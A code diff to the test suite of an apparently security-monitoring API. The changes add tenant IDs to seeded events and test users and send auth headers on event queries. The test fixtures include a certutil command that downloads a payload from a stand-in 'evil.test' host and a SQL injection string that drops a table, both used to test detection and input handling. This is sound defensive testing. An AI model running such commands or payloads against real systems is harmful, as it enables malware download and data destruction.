@@ -242,6 +242,7 @@ async def _seed_event_and_detection(
     explanation: Optional[str] = "Matched encoded powershell --token=LeakSecret99",
     rule_metadata: Optional[Dict[str, Any]] = None,
     source_type: str = SourceTypeEnum.SYSMON.value,
+    tenant_id: Optional[str] = None,
 ) -> tuple[NormalizedEvent, DetectionResultRecord]:
     ing_id = str(uuid4())
     ev_id = str(uuid4())
@@ -284,7 +285,7 @@ async def _seed_event_and_detection(
         domain=domain,
         command_line=command_line,
         severity=severity,
-        event_metadata={},
+        event_metadata={"tenant_id": tenant_id} if tenant_id else {},
         normalization_status=NormalizationStatusEnum.NORMALIZED.value,
         normalization_errors=[],
         normalization_warnings=[],
@@ -304,17 +305,24 @@ async def _seed_event_and_detection(
         }
     )
 
+    if tenant_id:
+        meta["tenant_id"] = tenant_id
+
+    source_ref: Dict[str, Any] = {
+        "event_id": ev_id,
+        "timestamp": source_ref_timestamp or "2026-12-05T14:00:00Z",
+        "host": source_ref_host,
+        "event_type": norm_row.event_type,
+    }
+    if tenant_id:
+        source_ref["tenant_id"] = tenant_id
+
     det_row = DetectionResultRecord(
         detection_id=det_id,
         normalized_event_row_id=norm_row.id,
         source_event_id=ev_id,
         ingestion_id=ing_id,
-        source_event_ref={
-            "event_id": ev_id,
-            "timestamp": source_ref_timestamp or "2026-12-05T14:00:00Z",
-            "host": source_ref_host,
-            "event_type": norm_row.event_type,
-        },
+        source_event_ref=source_ref,
         event_timestamp=event_timestamp,
         detector_type=detector_type,
         detector_id=detector_id,
@@ -851,10 +859,16 @@ def test_day45_rest_endpoints_fts_rbac_polling_and_rate_limit_live_pg() -> None:
     class TestTokenVerifier:
         TOKENS = {
             "tok-readonly": AuthenticatedPrincipal(
-                user_id="u-ro", username="viewer_ro", role=AuthRoleEnum.READ_ONLY
+                user_id="u-ro",
+                username="viewer_ro",
+                role=AuthRoleEnum.READ_ONLY,
+                tenant_id="default",
             ),
             "tok-analyst": AuthenticatedPrincipal(
-                user_id="u-an", username="soc_analyst", role=AuthRoleEnum.ANALYST
+                user_id="u-an",
+                username="soc_analyst",
+                role=AuthRoleEnum.ANALYST,
+                tenant_id="default",
             ),
         }
 
@@ -891,6 +905,7 @@ def test_day45_rest_endpoints_fts_rbac_polling_and_rate_limit_live_pg() -> None:
                     command_line="certutil.exe -urlcache -split -f https://evil.test/payload.exe",
                     domain="beacon.day45-fts.test",
                     event_timestamp="2026-12-05T19:01:00Z",
+                    tenant_id="default",
                 )
                 alert_svc = AlertService(min_severity_to_alert=2)
                 inc_svc = IncidentService()
@@ -904,6 +919,7 @@ def test_day45_rest_endpoints_fts_rbac_polling_and_rate_limit_live_pg() -> None:
                     host="api-host-02",
                     detector_id="6d4a8e21-8f2c-4a6b-9d1e-0a1b2c3d1002",
                     event_timestamp="2026-12-05T19:02:00Z",
+                    tenant_id="default",
                 )
                 alert_out2 = await alert_svc.process_detection_result(s, det2, n_ev2)
                 assert alert_out2.record is not None
@@ -961,6 +977,7 @@ def test_day45_rest_endpoints_fts_rbac_polling_and_rate_limit_live_pg() -> None:
         r_ev_fts = client.get(
             "/api/v1/events",
             params={"source": "sysmon", "command_line": "certutil.exe urlcache", "domain": "beacon.day45-fts.test", "limit": 100},
+            headers=ro_headers,
         )
         assert r_ev_fts.status_code == 200
         assert any(item["event_id"] == ev_id for item in r_ev_fts.json()["items"])
@@ -968,6 +985,7 @@ def test_day45_rest_endpoints_fts_rbac_polling_and_rate_limit_live_pg() -> None:
         r_ev = client.get(
             "/api/v1/events",
             params={"source": "sysmon", "command_line": "certutil urlcache", "domain": "beacon.day45-fts.test", "limit": 100},
+            headers=ro_headers,
         )
         assert r_ev.status_code == 200
         assert any(item["event_id"] == ev_id for item in r_ev.json()["items"])
@@ -975,6 +993,7 @@ def test_day45_rest_endpoints_fts_rbac_polling_and_rate_limit_live_pg() -> None:
         r_ev_search = client.get(
             "/api/v1/events",
             params={"search": "day45-fts", "limit": 100},
+            headers=ro_headers,
         )
         assert r_ev_search.status_code == 200
         assert any(item["event_id"] == ev_id for item in r_ev_search.json()["items"])
@@ -982,6 +1001,7 @@ def test_day45_rest_endpoints_fts_rbac_polling_and_rate_limit_live_pg() -> None:
         r_ev_exact_dom = client.get(
             "/api/v1/events",
             params={"domain": "day45-fts.test", "limit": 100},
+            headers=ro_headers,
         )
         assert r_ev_exact_dom.status_code == 200
         assert not any(item["event_id"] == ev_id for item in r_ev_exact_dom.json()["items"])
@@ -990,15 +1010,16 @@ def test_day45_rest_endpoints_fts_rbac_polling_and_rate_limit_live_pg() -> None:
         r_sqli = client.get(
             "/api/v1/events",
             params={"command_line": "'; DROP TABLE normalized_events; --"},
+            headers=ro_headers,
         )
         assert r_sqli.status_code == 200
         assert r_sqli.json()["count"] == 0
 
-        r_ev_one = client.get(f"/api/v1/events/{ev_id}")
+        r_ev_one = client.get(f"/api/v1/events/{ev_id}", headers=ro_headers)
         assert r_ev_one.status_code == 200
         assert r_ev_one.json()["event_id"] == ev_id
-        assert client.get(f"/api/v1/events/{uuid4()}").status_code == 404
-        assert client.get("/api/v1/events?bad_param=1").status_code == 422
+        assert client.get(f"/api/v1/events/{uuid4()}", headers=ro_headers).status_code == 404
+        assert client.get("/api/v1/events?bad_param=1", headers=ro_headers).status_code == 422
 
         # 3. Alerts GET + `?since=` cursor + detail
         assert client.get("/api/v1/alerts", headers={"Authorization": "Bearer bad-tok"}).status_code == 401
@@ -1106,7 +1127,10 @@ def test_day45_postgres_failure_rollback_and_sanitized_500() -> None:
 
     exploding_db = ExplodingDb()
     principal = AuthenticatedPrincipal(
-        user_id="u-an", username="soc_analyst", role=AuthRoleEnum.ANALYST
+        user_id="u-an",
+        username="soc_analyst",
+        role=AuthRoleEnum.ANALYST,
+        tenant_id="default",
     )
 
     class AllowVerifier:
